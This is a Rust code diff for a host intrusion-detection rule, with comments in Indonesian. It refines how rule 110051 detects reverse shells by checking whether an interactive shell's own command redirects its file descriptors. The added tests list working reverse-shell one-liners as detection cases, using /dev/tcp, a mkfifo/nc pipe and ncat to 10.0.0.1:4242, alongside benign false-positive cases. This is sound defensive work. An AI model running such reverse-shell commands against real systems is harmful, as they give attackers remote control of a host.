@@ -372,6 +372,31 @@ fn has_pipe_to_shell(cmd_lower: &str, triggers_in_quote: &[&str]) -> bool {
     false
 }
 
+/// Cek shell interaktif yang fd-nya dialihkan (`bash -i >& ...`, `/bin/sh -i 2>&1 | nc ...`).
+/// `-i` harus opsi milik shell itu sendiri dan `>&` berada di perintah yang sama, sehingga
+/// `foo 2>&1; bar | grep -i baz` tidak cocok.
+// ponytail: pemisahan perintah tidak membaca kutipan; pakai tokenizer shell bila FP/FN muncul lagi.
+fn has_redirected_interactive_shell(cmd_lower: &str) -> bool {
+    cmd_lower
+        .split([';', '|', '\n'])
+        .flat_map(|part| part.split("&&"))
+        .filter(|simple_cmd| simple_cmd.contains(">&"))
+        .any(|simple_cmd| {
+            let mut after_shell = false;
+            simple_cmd.split_ascii_whitespace().any(|raw| {
+                let token = raw.trim_start_matches(['\'', '"', '`', '(', '{', '$']);
+                if after_shell && token.starts_with('-') {
+                    return token
+                        .strip_prefix("-i")
+                        .is_some_and(|rest| !rest.starts_with(|c: char| c.is_ascii_alphanumeric()));
+                }
+                let name = token.rsplit('/').next().unwrap_or(token);
+                after_shell = matches!(name, "sh" | "bash" | "dash" | "zsh" | "shell" | "shell}");
+                false
+            })
+        })
+}
+
 /// Cek substring berbatas kata kanan yang diawali minimal satu whitespace ASCII (`\s+<token>\b`).
 fn has_ws_prefixed_token(haystack_lower: &str, token: &str) -> bool {
     let bytes = haystack_lower.as_bytes();
@@ -1177,9 +1202,7 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
         && has_pipe_to_shell(&cmd, &["curl ", "wget "]))
         || cmd.contains("/dev/tcp/")
         || cmd.contains("/dev/udp/")
-        || (image_ends_with_any(&img, &["/bash", "/sh", "/zsh"])
-            && (cmd.contains(" -i ") || cmd.ends_with(" -i"))
-            && cmd.contains(">&"))
+        || (image_ends_with_any(&img, &["/bash", "/sh", "/zsh"]) && has_redirected_interactive_shell(&cmd))
     {
         matches.push((
             10,
@@ -2411,6 +2434,33 @@ mod tests {
         ] {
             let ok_ev = mk_event(img, cmd, "/usr/bin/bash", "bash");
             assert_eq!(evaluate_process_event(&ok_ev), None, "false positive linux: {cmd}");
+        }
+    }
+
+    #[test]
+    fn rule_110051_interactive_shell_needs_its_own_redirect() {
+        for cmd in [
+            "bash -i >& /dev/tcp/10.0.0.1/4242 0>&1",
+            "bash -c rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4242 >/tmp/f",
+            "bash -c 'exec 5<>$fd; sh -i <&5 >&5 2>&5'",
+            "bash -c \"/bin/bash --norc -i>&3\"",
+            "sh -c grep -i foo /etc/hosts; $SHELL -i 2>&1 | ncat 10.0.0.1 4242",
+        ] {
+            let ev = mk_event("/usr/bin/bash", cmd, "/usr/sbin/nginx", "nginx: worker");
+            assert_eq!(evaluate_process_event(&ev).map(|m| m.rule_id), Some("110051"), "missed: {cmd}");
+        }
+
+        // `-i` milik grep/sed/curl/ssh dan `2>&1` di perintah lain bukan reverse shell (FP live 2026-12-24).
+        for cmd in [
+            "bash -c tailscale status 2>&1; echo \"---\"; tailscale status | grep -i neris || echo none",
+            "bash -c source snap.sh >/dev/null 2>&1 || true && eval 'docker logs x 2>&1 | grep -i error'",
+            "bash -c sed -i 's/a/b/' conf.txt 2>&1",
+            "bash -c ssh -i key.pem host 'bash -s' 2>&1",
+            "bash -c curl -sS -I https://example.com 2>&1 | head",
+            "bash -c bash -i; make 2>&1 | tail",
+        ] {
+            let ev = mk_event("/usr/bin/bash", cmd, "/usr/bin/bash", "bash");
+            assert_eq!(evaluate_process_event(&ev), None, "false positive linux: {cmd}");
         }
     }
 }
